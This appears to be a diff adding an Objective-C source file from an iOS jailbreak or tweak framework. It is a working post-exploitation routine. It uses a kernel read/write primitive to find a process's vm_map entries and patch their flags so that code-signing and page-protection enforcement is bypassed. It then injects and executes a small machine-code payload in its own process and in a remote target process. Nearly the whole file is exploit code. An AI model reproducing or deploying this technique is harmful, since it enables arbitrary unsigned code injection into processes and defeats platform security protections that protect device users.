@@ -1,0 +1,428 @@
+#import "TCExecProbe.h"
+#import "TCKernel.h"
+#import "TCProcess.h"
+#import "TCWatcher.h"
+#import "duo_milestone.h"
+
+#import <dlfcn.h>
+#import <errno.h>
+#import <mach/mach.h>
+#import <mach/mach_vm.h>
+#import <string.h>
+#import <sys/mman.h>
+#import <unistd.h>
+
+/*
+ * xnu-13432 / 24A446 vm_map_entry layout (from the kernel type encodings and
+ * the signed lara-f2 profile):
+ *   +0x08 links.next (packed/PAC-signed 42-bit heap pointer)
+ *   +0x10 vme_start
+ *   +0x18 vme_end
+ *   +0x38 vm_map_entry flags (u32):
+ *          bits  4..6  protection
+ *          bits  8..11 max_protection
+ *          bit  20     csm_associated
+ *          bit  24     vme_xnu_user_debug
+ *   vm_map header: +0x00 links.next (first entry), +0x28 nentries
+ *
+ * An anonymous page faulted through an entry with vme_xnu_user_debug set is
+ * retyped XNU_USER_DEBUG by the pmap; SPTM allows RX permissions for that
+ * frame type. Setting csm_associated makes vm_map_protect skip the TXM
+ * debug-region association call. The page can then be made RX and executed.
+ */
+enum {
+    EPEntryNextOffset = 0x08,
+    EPEntryStartOffset = 0x10,
+    EPEntryEndOffset = 0x18,
+    EPEntryFlagsOffset = 0x38,
+    EPEntryScanBytes = 0x40,
+    EPFlagProtShift = 4,
+    EPFlagProtMask = 0x70,
+    EPFlagMaxProtShift = 8,
+    EPFlagMaxProtMask = 0xf00,
+    EPFlagCSMAssociated = 0x00100000,
+    EPFlagXNUUserDebug = 0x01000000,
+    EPTaskMapOffset = 0x28,
+    EPProcROOffset = 0x18,
+    EPProcROTaskOffset = 0x08,
+};
+
+/* mov w0, #0x1337; ret */
+static const uint8_t kEPPayload[] = {
+    0xE0, 0x66, 0x82, 0x52, 0xC0, 0x03, 0x5F, 0xD6,
+};
+
+static NSError *EPError(NSInteger code, NSString *message) {
+    return [NSError errorWithDomain:@"TweakCore.ExecProbe" code:code
+                           userInfo:@{NSLocalizedDescriptionKey:
+                               message ?: @"exec probe failed"}];
+}
+
+static uint64_t EPNormalizePointer(uint64_t raw) {
+    if (!raw) return 0;
+    uint64_t c42 = raw & 0x3ffffffffffULL;
+    if (c42 & 0x20000000000ULL) c42 |= ~0x3ffffffffffULL;
+    if (c42 >= 0xfffffe0000000000ULL && c42 != ~0ULL) return c42;
+    uint64_t v = raw & 0x00ffffffffffffffULL;
+    if (v & 0x0000800000000000ULL) v |= 0xff00000000000000ULL;
+    if (v >= 0xfffff00000000000ULL && v != ~0ULL) return v;
+    return c42;
+}
+
+static BOOL EPIsKernelPointer(uint64_t value) {
+    return value >= 0xfffffe0000000000ULL && value != ~0ULL;
+}
+
+static BOOL EPRead(TCKernel *kernel, uint64_t address, void *buffer,
+                   size_t size) {
+    if ([kernel readAddress:address buffer:buffer size:size]) return YES;
+    usleep(5000);
+    return [kernel readAddress:address buffer:buffer size:size];
+}
+
+static uint64_t EPTaskForProc(TCKernel *kernel, uint64_t proc,
+                              BOOL *fromProcROOut) {
+    uint64_t procRO = 0, task = 0;
+    if (EPRead(kernel, proc + EPProcROOffset, &procRO, sizeof(procRO))) {
+        procRO = EPNormalizePointer(procRO);
+        if (EPIsKernelPointer(procRO) &&
+            EPRead(kernel, procRO + EPProcROTaskOffset, &task,
+                   sizeof(task))) {
+            task = EPNormalizePointer(task);
+            if (EPIsKernelPointer(task)) {
+                if (fromProcROOut) *fromProcROOut = YES;
+                return task;
+            }
+        }
+    }
+    /* Fallback to proc->task offset used by the 24A446 iPad14,6 table. */
+    if (EPRead(kernel, proc + 0x768, &task, sizeof(task))) {
+        task = EPNormalizePointer(task);
+        if (EPIsKernelPointer(task)) {
+            if (fromProcROOut) *fromProcROOut = NO;
+            return task;
+        }
+    }
+    return 0;
+}
+
+static uint64_t EPMapForTask(TCKernel *kernel, uint64_t task) {
+    uint64_t mapRaw = 0;
+    if (!EPRead(kernel, task + EPTaskMapOffset, &mapRaw, sizeof(mapRaw)))
+        return 0;
+    uint64_t map = EPNormalizePointer(mapRaw);
+    return EPIsKernelPointer(map) ? map : 0;
+}
+
+static BOOL EPFindEntry(TCKernel *kernel, uint64_t map, uint64_t va,
+                        uint64_t *entryOut, uint32_t *flagsOut,
+                        uint32_t *scannedOut) {
+    uint64_t starts[2] = {0, 0};
+    (void)EPRead(kernel, map + 0x00, &starts[0], sizeof(starts[0]));
+    (void)EPRead(kernel, map + 0x08, &starts[1], sizeof(starts[1]));
+    uint32_t scanned = 0;
+    for (int s = 0; s < 2; ++s) {
+        uint64_t entry = EPNormalizePointer(starts[s]);
+        for (uint32_t i = 0; i < 20000 && EPIsKernelPointer(entry); ++i) {
+            uint8_t raw[EPEntryScanBytes];
+            if (!EPRead(kernel, entry, raw, sizeof(raw))) break;
+            uint64_t nextRaw = 0, start = 0, end = 0;
+            uint32_t flags = 0;
+            memcpy(&nextRaw, raw + EPEntryNextOffset, sizeof(nextRaw));
+            memcpy(&start, raw + EPEntryStartOffset, sizeof(start));
+            memcpy(&end, raw + EPEntryEndOffset, sizeof(end));
+            memcpy(&flags, raw + EPEntryFlagsOffset, sizeof(flags));
+            scanned++;
+            if (start < end && va >= start && va < end) {
+                if (entryOut) *entryOut = entry;
+                if (flagsOut) *flagsOut = flags;
+                if (scannedOut) *scannedOut = scanned;
+                return YES;
+            }
+            uint64_t next = EPNormalizePointer(nextRaw);
+            if (!EPIsKernelPointer(next) || next == entry || next == map)
+                break;
+            entry = next;
+        }
+    }
+    if (scannedOut) *scannedOut = scanned;
+    return NO;
+}
+
+static BOOL EPPatchEntryFlags(TCKernel *kernel, uint64_t entry,
+                              uint32_t *oldFlagsOut, uint32_t *newFlagsOut) {
+    uint64_t oldWord = 0;
+    if (!EPRead(kernel, entry + EPEntryFlagsOffset, &oldWord,
+                sizeof(oldWord)))
+        return NO;
+    uint32_t oldFlags = (uint32_t)(oldWord & 0xffffffffULL);
+    uint32_t newFlags = oldFlags;
+    newFlags = (newFlags & ~(uint32_t)EPFlagMaxProtMask) |
+        (7u << EPFlagMaxProtShift);          /* max_prot = R|W|X */
+    newFlags |= EPFlagCSMAssociated;          /* skip TXM in vm_map_protect */
+    newFlags |= EPFlagXNUUserDebug;           /* XNU_USER_DEBUG frame type */
+    uint64_t newWord = (oldWord & 0xffffffff00000000ULL) |
+        (uint64_t)newFlags;
+    if (oldFlagsOut) *oldFlagsOut = oldFlags;
+    if (newFlagsOut) *newFlagsOut = newFlags;
+    if (newWord == oldWord) return YES;
+    BOOL ok = NO;
+    if (newWord > oldWord) {
+        ok = [kernel kmax64:entry + EPEntryFlagsOffset value:newWord];
+    } else {
+        ok = [kernel write64:entry + EPEntryFlagsOffset value:newWord
+                    observed:NO];
+    }
+    if (!ok) return NO;
+    uint64_t verify = 0;
+    if (!EPRead(kernel, entry + EPEntryFlagsOffset, &verify, sizeof(verify)))
+        return NO;
+    return verify == newWord;
+}
+
+static NSString *EPDescribeFlags(uint32_t flags) {
+    return [NSString stringWithFormat:
+        @"flags=0x%08x prot=%u maxprot=%u csm=%u debug=%u",
+        flags,
+        (unsigned)((flags & EPFlagProtMask) >> EPFlagProtShift),
+        (unsigned)((flags & EPFlagMaxProtMask) >> EPFlagMaxProtShift),
+        (unsigned)((flags & EPFlagCSMAssociated) != 0),
+        (unsigned)((flags & EPFlagXNUUserDebug) != 0)];
+}
+
+BOOL TCExecProbeSelfTest(NSString **summary, NSError **error) {
+    TCKernel *kernel = TCKernel.shared;
+    if (!kernel.ready) {
+        if (error) *error = EPError(1, @"KRW is not ready");
+        return NO;
+    }
+    TCProcessInfo *selfInfo =
+        [TCProcess.shared processForPID:getpid()];
+    if (!selfInfo || !selfInfo.procAddress) {
+        if (error) *error = EPError(2, @"could not resolve own proc");
+        return NO;
+    }
+    void *page = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE,
+                      MAP_PRIVATE | MAP_ANON, -1, 0);
+    if (page == MAP_FAILED) {
+        if (error) *error = EPError(3, [NSString stringWithFormat:
+            @"mmap failed errno=%d", errno]);
+        return NO;
+    }
+    uint64_t va = (uint64_t)(uintptr_t)page;
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"TCVMPROBE SELF mmap=0x%llx proc=0x%llx",
+        (unsigned long long)va,
+        (unsigned long long)selfInfo.procAddress]);
+
+    BOOL fromProcRO = NO;
+    uint64_t task = EPTaskForProc(kernel, selfInfo.procAddress, &fromProcRO);
+    uint64_t map = task ? EPMapForTask(kernel, task) : 0;
+    if (!task || !map) {
+        if (error) *error = EPError(4, [NSString stringWithFormat:
+            @"task/map unavailable task=0x%llx map=0x%llx",
+            (unsigned long long)task, (unsigned long long)map]);
+        return NO;
+    }
+    uint64_t entry = 0;
+    uint32_t flags = 0, scanned = 0;
+    if (!EPFindEntry(kernel, map, va, &entry, &flags, &scanned)) {
+        if (error) *error = EPError(5, [NSString stringWithFormat:
+            @"vm_map entry not found va=0x%llx scanned=%u map=0x%llx",
+            (unsigned long long)va, scanned, (unsigned long long)map]);
+        return NO;
+    }
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"TCVMPROBE SELF found task=0x%llx(via=%@) map=0x%llx entry=0x%llx "
+        @"scanned=%u %@",
+        (unsigned long long)task, fromProcRO ? @"proc_ro" : @"proc_task",
+        (unsigned long long)map, (unsigned long long)entry, scanned,
+        EPDescribeFlags(flags)]);
+
+    uint32_t oldFlags = 0, newFlags = 0;
+    if (!EPPatchEntryFlags(kernel, entry, &oldFlags, &newFlags)) {
+        if (error) *error = EPError(6, @"vm_map entry flag patch failed");
+        return NO;
+    }
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"TCVMPROBE SELF patched entry=0x%llx %@ -> %@",
+        (unsigned long long)entry,
+        EPDescribeFlags(oldFlags), EPDescribeFlags(newFlags)]);
+
+    memcpy(page, kEPPayload, sizeof(kEPPayload));
+    kern_return_t kr = mach_vm_protect(mach_task_self(),
+        (mach_vm_address_t)va, 0x4000, FALSE,
+        VM_PROT_READ | VM_PROT_EXECUTE);
+    int mpRet = -999;
+    int mpErrno = 0;
+    if (kr != KERN_SUCCESS) {
+        errno = 0;
+        mpRet = mprotect(page, 0x4000, PROT_READ | PROT_EXEC);
+        mpErrno = errno;
+    }
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"TCVMPROBE SELF protect mach_vm_protect=0x%x mprotect=%d errno=%d",
+        (unsigned)kr, mpRet, mpErrno]);
+    if (kr != KERN_SUCCESS && mpRet != 0) {
+        if (error) *error = EPError(7, [NSString stringWithFormat:
+            @"could not make page executable kr=0x%x errno=%d",
+            (unsigned)kr, mpErrno]);
+        return NO;
+    }
+    __builtin___clear_cache((char *)page, (char *)page + 0x4000);
+    uint32_t (*fn)(void) = (uint32_t (*)(void))((uintptr_t)page);
+    uint32_t result = fn();
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"TCVMPROBE SELF call result=0x%x", result]);
+    if (result != 0x1337) {
+        if (error) *error = EPError(8, [NSString stringWithFormat:
+            @"unexpected payload result 0x%x", result]);
+        return NO;
+    }
+    if (summary) *summary = [NSString stringWithFormat:
+        @"va=0x%llx entry=0x%llx scanned=%u result=0x%x",
+        (unsigned long long)va, (unsigned long long)entry, scanned,
+        result];
+    return YES;
+}
+
+BOOL TCExecProbeRemote(uint64_t targetProcAddress, NSString **summary,
+                       NSError **error) {
+    TCKernel *kernel = TCKernel.shared;
+    if (!kernel.ready) {
+        if (error) *error = EPError(20, @"KRW is not ready");
+        return NO;
+    }
+    BOOL fromProcRO = NO;
+    uint64_t task = EPTaskForProc(kernel, targetProcAddress, &fromProcRO);
+    uint64_t map = task ? EPMapForTask(kernel, task) : 0;
+    if (!task || !map) {
+        if (error) *error = EPError(21, [NSString stringWithFormat:
+            @"target task/map unavailable task=0x%llx map=0x%llx",
+            (unsigned long long)task, (unsigned long long)map]);
+        return NO;
+    }
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"TCVMPROBE REMOTE proc=0x%llx task=0x%llx(via=%@) map=0x%llx",
+        (unsigned long long)targetProcAddress, (unsigned long long)task,
+        fromProcRO ? @"proc_ro" : @"proc_task", (unsigned long long)map]);
+
+    uint64_t mmapArgs[8] = {0, 0x4000, PROT_READ | PROT_WRITE,
+        MAP_PRIVATE | MAP_ANON, (uint64_t)-1, 0, 0, 0};
+    uint64_t va = 0;
+    NSError *callError = nil;
+    if (!krw_duo_general_call_name("mmap", mmapArgs, &va, &callError)) {
+        if (error) *error = callError ?: EPError(22, @"target mmap failed");
+        return NO;
+    }
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"TCVMPROBE REMOTE mmap=0x%llx", (unsigned long long)va]);
+    if (!va || va == ~0ULL) {
+        if (error) *error = EPError(23, [NSString stringWithFormat:
+            @"target mmap returned 0x%llx", (unsigned long long)va]);
+        return NO;
+    }
+
+    uint64_t entry = 0;
+    uint32_t flags = 0, scanned = 0;
+    if (!EPFindEntry(kernel, map, va, &entry, &flags, &scanned)) {
+        if (error) *error = EPError(24, [NSString stringWithFormat:
+            @"target vm_map entry not found va=0x%llx scanned=%u",
+            (unsigned long long)va, scanned]);
+        return NO;
+    }
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"TCVMPROBE REMOTE found entry=0x%llx scanned=%u %@",
+        (unsigned long long)entry, scanned, EPDescribeFlags(flags)]);
+
+    uint32_t oldFlags = 0, newFlags = 0;
+    if (!EPPatchEntryFlags(kernel, entry, &oldFlags, &newFlags)) {
+        if (error) *error = EPError(25, @"target vm_map flag patch failed");
+        return NO;
+    }
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"TCVMPROBE REMOTE patched entry=0x%llx %@ -> %@",
+        (unsigned long long)entry,
+        EPDescribeFlags(oldFlags), EPDescribeFlags(newFlags)]);
+
+    callError = nil;
+    if (!krw_duo_general_write(va, kEPPayload, sizeof(kEPPayload),
+                               &callError)) {
+        if (error) *error = callError ?: EPError(26, @"target payload write failed");
+        return NO;
+    }
+
+    /* Prefer the Mach trap (no MAC mprotect hook). Fall back to mprotect. */
+    kern_return_t kr = KERN_FAILURE;
+    BOOL haveMachResult = NO;
+    uint64_t selfSymAddr = (uint64_t)(uintptr_t)
+        dlsym(RTLD_DEFAULT, "mach_task_self_");
+    if (selfSymAddr) {
+        uint32_t taskPort = 0;
+        NSError *readError = nil;
+        if (krw_duo_general_read(selfSymAddr, &taskPort, sizeof(taskPort),
+                                 &readError) && taskPort) {
+            uint64_t vmArgs[8] = {taskPort, va, 0x4000, 0 /*set_max*/,
+                VM_PROT_READ | VM_PROT_EXECUTE, 0, 0, 0};
+            uint64_t vmRet = 0;
+            NSError *vmError = nil;
+            if (krw_duo_general_call_name("mach_vm_protect", vmArgs, &vmRet,
+                                          &vmError)) {
+                kr = (kern_return_t)(int32_t)(uint32_t)vmRet;
+                haveMachResult = YES;
+            } else {
+                TCTweakCoreWatcherLog([NSString stringWithFormat:
+                    @"TCVMPROBE REMOTE mach_vm_protect call failed: %@",
+                    vmError.localizedDescription ?: @"unknown"]);
+            }
+        } else {
+            TCTweakCoreWatcherLog([NSString stringWithFormat:
+                @"TCVMPROBE REMOTE mach_task_self_ read failed port=%u err=%@",
+                taskPort, readError.localizedDescription ?: @"unknown"]);
+        }
+    } else {
+        TCTweakCoreWatcherLog(@"TCVMPROBE REMOTE mach_task_self_ unavailable");
+    }
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"TCVMPROBE REMOTE mach_vm_protect ok=%d kr=0x%x",
+        haveMachResult, (unsigned)kr]);
+    if (!haveMachResult || kr != KERN_SUCCESS) {
+        uint64_t mpArgs[8] = {va, 0x4000,
+            VM_PROT_READ | VM_PROT_EXECUTE, 0, 0, 0, 0, 0};
+        uint64_t mpRet = 0;
+        NSError *mpError = nil;
+        BOOL mpOK = krw_duo_general_call_name("mprotect", mpArgs, &mpRet,
+                                              &mpError);
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"TCVMPROBE REMOTE mprotect ok=%d ret=0x%llx err=%@",
+            mpOK, (unsigned long long)mpRet,
+            mpError.localizedDescription ?: @"none"]);
+        if (!mpOK || (uint32_t)mpRet != 0) {
+            if (error) *error = EPError(27, [NSString stringWithFormat:
+                @"could not make target page executable kr=0x%x mret=0x%llx",
+                (unsigned)kr, (unsigned long long)mpRet]);
+            return NO;
+        }
+    }
+
+    uint64_t result = 0;
+    callError = nil;
+    if (!krw_duo_general_call_address(va, NULL, &result, &callError)) {
+        if (error) *error = callError ?: EPError(28, @"target payload call failed");
+        return NO;
+    }
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"TCVMPROBE REMOTE call result=0x%llx",
+        (unsigned long long)result]);
+    if ((uint32_t)result != 0x1337) {
+        if (error) *error = EPError(29, [NSString stringWithFormat:
+            @"unexpected target payload result 0x%llx",
+            (unsigned long long)result]);
+        return NO;
+    }
+    if (summary) *summary = [NSString stringWithFormat:
+        @"va=0x%llx entry=0x%llx scanned=%u result=0x%llx",
+        (unsigned long long)va, (unsigned long long)entry, scanned,
+        (unsigned long long)result];
+    return YES;
+}
